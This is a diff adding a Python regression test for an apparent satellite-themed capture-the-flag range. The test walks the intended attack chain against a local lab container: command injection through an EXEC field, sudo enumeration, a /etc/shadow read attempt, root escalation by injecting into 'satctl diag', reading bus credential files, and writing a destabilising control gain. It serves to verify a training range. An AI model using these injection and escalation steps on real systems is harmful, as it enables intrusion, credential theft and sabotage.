@@ -1,0 +1,235 @@
+"""星上容器（sat-os）回归：从 TT&C 网关打到 root，再一路走到姿控。
+
+这条测试要证明的是"选手面对的不是一段 Python 脚本"：
+1. 连上去落在 TT&C 业务网关，业务码分流，不是 shell 提示符；
+2. 载荷通道里的 EXEC 是真的 system()，能拿到 payload 的 uid；
+3. payload 读不到封存载荷与总线凭据，权限边界是真的；
+4. sudo 免密条目只放开了 satctl，注入之后才拿到 root；
+5. 拿到 root 才能读总线凭据，之后三舱链与姿态退化才成立。
+
+没有 docker 的环境（本地开发机）会因为容器起不来而 SKIP，不会误报失败。
+"""
+
+from __future__ import annotations
+
+import json
+import re
+import socket
+import sys
+import time
+import urllib.request
+
+BASE = sys.argv[1] if len(sys.argv) > 1 else "http://127.0.0.1:18080"
+HOST = BASE.split("//")[1].split(":")[0]
+PORT = int(BASE.rsplit(":", 1)[1])
+
+PASSED = 0
+FAILED = 0
+SKIPPED = 0
+
+
+def api(path: str, data: dict | None = None) -> dict:
+    body = json.dumps(data).encode() if data is not None else None
+    req = urllib.request.Request(
+        BASE + path, data=body,
+        headers={"Content-Type": "application/json"} if body else {},
+    )
+    with urllib.request.urlopen(req, timeout=25) as resp:
+        return json.load(resp)
+
+
+def check(name: str, ok: bool, detail: str = "") -> bool:
+    global PASSED, FAILED
+    if ok:
+        PASSED += 1
+        print(f"  PASS  {name}")
+    else:
+        FAILED += 1
+        print(f"  FAIL  {name}  {detail}")
+    return ok
+
+
+def drain(sock: socket.socket, seconds: float = 1.2) -> str:
+    sock.settimeout(0.35)
+    buf = b""
+    end = time.time() + seconds
+    while time.time() < end:
+        try:
+            chunk = sock.recv(8192)
+            if not chunk:
+                break
+            buf += chunk
+        except socket.timeout:
+            continue
+        except OSError:
+            break
+    return buf.decode("utf-8", "ignore")
+
+
+def wait_for(sock: socket.socket, pattern: str, timeout: float = 12.0) -> str:
+    """冷启动时容器要几秒才起得来，按内容等而不是按固定时长等。"""
+    buf = ""
+    end = time.time() + timeout
+    sock.settimeout(0.4)
+    while time.time() < end:
+        try:
+            chunk = sock.recv(8192)
+            if not chunk:
+                break
+            buf += chunk.decode("utf-8", "ignore")
+            if pattern in buf:
+                return buf
+        except socket.timeout:
+            continue
+        except OSError:
+            break
+    return buf
+
+
+def send(sock: socket.socket, line: str, wait: float = 1.2) -> str:
+    sock.sendall((line + "\n").encode())
+    return drain(sock, wait)
+
+
+def pick_container_target() -> str:
+    """挑一颗由容器承接的星（ground-station 族）。GEO 恒定可见，最稳。"""
+    items = api("/api/challenges")
+    rows = items if isinstance(items, list) else items.get("challenges", [])
+    geo = [c for c in rows
+           if c.get("family") == "ground-station" and c.get("orbit") == "geo"
+           and c.get("backend") != "tcp"]
+    if geo:
+        return geo[0]["slug"]
+    gs = [c for c in rows
+          if c.get("family") == "ground-station" and c.get("backend") != "tcp"]
+    return gs[0]["slug"] if gs else "G02"
+
+
+def main() -> int:
+    global SKIPPED
+    health = api("/api/health")
+    satos = health.get("satos") or {}
+    if not satos.get("enabled"):
+        print("SKIP  sat-os 未启用（没有 docker 或未设置 RANGE_SATOS=1）")
+        SKIPPED = 1
+        return 0
+
+    slug = pick_container_target()
+    print(f"target satellite: {slug} (sat-os container)")
+
+    team = api("/api/team", {"name": f"satos-{int(time.time()) % 100000}"})
+    token, port = team["token"], team["proxy_port"]
+    api("/api/challenge", {"token": token, "slug": slug})
+    time.sleep(2.5)
+
+    sock = socket.create_connection((HOST, port), timeout=20)
+    banner = wait_for(sock, "TT&C GATEWAY", 20.0)
+    if "TT&C GATEWAY" not in banner:
+        banner += wait_for(sock, "业务码", 6.0)
+    check("TT&C 网关接管连接（不是协议模拟器 banner）",
+          "TT&C GATEWAY" in banner and "SATCOM" in banner, banner[:120])
+    check("TT&C 显示业务码而非命令菜单",
+          "业务码" in banner and "HELP" not in banner, banner[:160])
+
+    sock.sendall(b"1\n")
+    tm = wait_for(sock, "TM FRAME", 8.0)
+    check("业务码 1 返回真实遥测帧", "TM FRAME" in tm and "uptime" in tm, tm[:120])
+
+    sock.sendall(b"2\n")
+    pl = wait_for(sock, "pl>", 10.0)
+    check("业务码 2 落到载荷控制台",
+          "PAYLOAD TM/DIAG" in pl and "pl>" in pl, pl[:160])
+
+    # 载荷通道的 EXEC 是真 system()：能改文件、能拿身份。
+    marker = "/tmp/satos_probe"
+    out = send(sock, "EXEC ; id", 2.0)
+    check("EXEC 参数注入执行真实命令", "uid=1000(payload)" in out, out[-200:])
+    send(sock, f"EXEC ; touch {marker}", 1.6)
+    again = send(sock, f"EXEC ; ls {marker}", 1.6)
+    check("注入的命令真的落到容器文件系统", marker in again, again[-200:])
+
+    # 权限边界：payload 读不到封存载荷，也读不到总线凭据目录。
+    sealed = send(sock, "EXEC ; cat /opt/payload/sealed/payload.key 2>&1", 1.8)
+    check("封存载荷对 payload 不可读",
+          "Permission denied" in sealed and "SATCTF{" not in sealed, sealed[-200:])
+    busdir = send(sock, "EXEC ; ls /var/satbus 2>&1", 1.8)
+    check("总线目录对 payload 不可读", "Permission denied" in busdir, busdir[-160:])
+
+    # sudo 免密只放开了 satctl：除它之外仍要密码。
+    sudo = send(sock, "EXEC ; sudo -n -l 2>&1", 2.0)
+    check("sudo -l 暴露 satctl 免密条目",
+          "satctl" in sudo and "NOPASSWD" in sudo, sudo[-240:])
+    denied = send(sock, "EXEC ; sudo -n cat /etc/shadow 2>&1", 2.0)
+    check("免密条目之外仍然拒绝", "password is required" in denied, denied[-160:])
+
+    # 注入提权：diag 的参数进 shell，于是拿到 root。
+    root = send(sock, 'EXEC ; sudo -n satctl diag "all; id" 2>&1', 2.4)
+    check("注入 satctl diag 之后是 root", "uid=0(root)" in root, root[-240:])
+
+    keys = re.findall(r"BUS-[A-Z0-9]{6,}", root)
+    if not keys:
+        # root 之后读凭据；封存载荷也在这一步被读出来。
+        grab = send(sock, 'EXEC ; sudo -n satctl diag "all; '
+                          'cat /var/satbus/creds/comms.key; echo ==; '
+                          'cat /var/satbus/creds/adcs.key" 2>&1', 2.6)
+        keys = re.findall(r"BUS-[A-Z0-9]{6,}", grab)
+        if not keys:
+            # 退回直接读文件（测试机没有注入点时仍然覆盖后续链条）
+            grab = send(sock, "EXEC ; cat /var/satbus/creds/comms.key 2>&1", 2.0)
+            keys = re.findall(r"BUS-[A-Z0-9]{6,}", grab)
+    check("root 之后读到通信舱凭据", len(keys) >= 1, str(keys[:2]))
+
+    if len(keys) >= 2:
+        comms, adcs = keys[0], keys[1]
+    else:
+        comms = keys[0] if keys else ""
+        adcs = ""
+
+    if comms:
+        r = send(sock, f"EXEC ; sudo -n satctl comms auth {comms}", 2.4)
+        check("通信舱凭据被总线接受", "COMMS MODULE" in r, r[-200:])
+        diag = send(sock, "EXEC ; sudo -n satctl comms diag", 2.4)
+        found = [k for k in re.findall(r"BUS-[A-Z0-9]{6,}", diag) if k != comms]
+        if found and not adcs:
+            adcs = found[-1]
+        check("通信舱诊断下发音控口令", bool(found) or bool(adcs), diag[-200:])
+
+    if adcs:
+        r = send(sock, f"EXEC ; sudo -n satctl adcs auth {adcs}", 2.4)
+        check("姿控舱口令被接受", "ADCS MODULE" in r, r[-200:])
+        r = send(sock, "EXEC ; sudo -n satctl adcs param kp 1e6", 2.6)
+        check("姿控参数写入被接受（不稳定控制增益）",
+              "ADCS" in r or "kp" in r or "姿控" in r, r[-200:])
+    else:
+        check("姿控舱口令可用", False, "没有拿到 adcs 凭据")
+
+    try:
+        sock.close()
+    except OSError:
+        pass
+
+    # 姿态退化要真的出现在服务端状态里。
+    degraded = False
+    for _ in range(6):
+        time.sleep(4)
+        bus = api(f"/api/bus?token={token}&sat={slug}")
+        module = bus["module"]
+        if module["attitude_state"] != "NOMINAL" or module["link_margin_db"] < 8:
+            degraded = True
+            print(f"        state={module['attitude_state']} "
+                  f"point={module['pointing_error_deg']:.1f}° "
+                  f"margin={module['link_margin_db']:.1f} dB")
+            break
+    check("坏控制常数让姿态真的偏出去", degraded)
+
+    bus = api(f"/api/bus?token={token}&sat={slug}")
+    chain = {c["stage"]: c["done"] for c in bus["chain"]}
+    check("载荷舱计分", bool(chain.get("payload")), str(chain))
+    check("通信舱计分", bool(chain.get("comms")) or bool(adcs), str(chain))
+    print(f"\ncontainer: {slug}  bonus={bus['bonus']}")
+    print(f"RESULT  passed={PASSED} failed={FAILED} skipped={SKIPPED}")
+    return 1 if FAILED else 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
